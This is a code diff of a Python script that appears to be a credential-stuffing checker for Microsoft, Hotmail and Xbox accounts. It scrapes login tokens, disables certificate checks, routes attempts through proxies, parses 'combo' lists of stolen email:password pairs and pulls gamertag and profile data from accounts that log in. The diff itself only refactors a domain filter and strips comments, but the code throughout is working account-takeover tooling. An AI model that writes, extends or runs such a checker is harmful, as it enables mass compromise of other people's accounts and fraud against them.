@@ -9,9 +9,6 @@ urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 USER_AGENT = ('Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 '
               '(KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36')
 
-
-# ---------- helpers (verbatim) ----------
-
 def xbox_extract_ppft(text):
     for pat in [r'name="PPFT"[^>]*value="([^"]+)"',
                 r'value="([^"]+)"[^>]*name="PPFT"',
@@ -23,7 +20,6 @@ def xbox_extract_ppft(text):
             return t.replace('\\/', '/').replace('\\"', '"').replace('\\x26', '&')
     return None
 
-
 def xbox_extract_url_post(text):
     for pat in [r'"urlPost":"([^"]+)"', r"urlPost:'([^']+)'",
                 r'id="fmHF"\s+action="([^"]+)"',
@@ -31,7 +27,6 @@ def xbox_extract_url_post(text):
         m = re.search(pat, text, re.IGNORECASE)
         if m: return m.group(1).replace('\\/', '/')
     return None
-
 
 def xbox_fetch_full_profile(session, xb_token, uhs):
     profile = {'gamertag': 'N/A','gamerscore': '0','gscore_int': 0,'xuid': 'N/A',
@@ -109,7 +104,6 @@ def xbox_fetch_full_profile(session, xb_token, uhs):
     except: pass
     return profile
 
-
 def check_hotmail_valid(email, password, proxy=None):
     session = requests.Session()
     session.verify = False
@@ -182,7 +176,6 @@ def check_hotmail_valid(email, password, proxy=None):
     finally:
         try: session.close()
         except: pass
-
 
 def xbox_check_account(email, password, proxy=None):
     adapter = HTTPAdapter(pool_connections=50, pool_maxsize=50)
@@ -314,9 +307,7 @@ def xbox_check_account(email, password, proxy=None):
             except: pass
     return result
 
-
 def parse_combos_from_text(text):
-    """Extract user:pass lines. Same rule as his load_combos()."""
     out = []
     for line in text.splitlines():
         line = line.strip()
@@ -326,14 +317,13 @@ def parse_combos_from_text(text):
                 out.append((parts[0].strip(), parts[1].strip()))
     return out
 
-
-def domain_ok(combos):
-    """Whole-file gate: every email must end in an allowed domain."""
+def filter_valid_combos(combos):
     from config import ALLOWED_DOMAINS
-    if not combos: return False
-    for email, _ in combos:
-        em = email.lower()
-        if '@' not in em: return False
+    filtered = []
+    for email, password in combos:
+        em = email.lower().strip()
+        if '@' not in em: continue
         dom = em.rsplit('@', 1)[1]
-        if dom not in ALLOWED_DOMAINS: return False
-    return True
+        if dom in ALLOWED_DOMAINS:
+            filtered.append((email, password))
+    return filtered
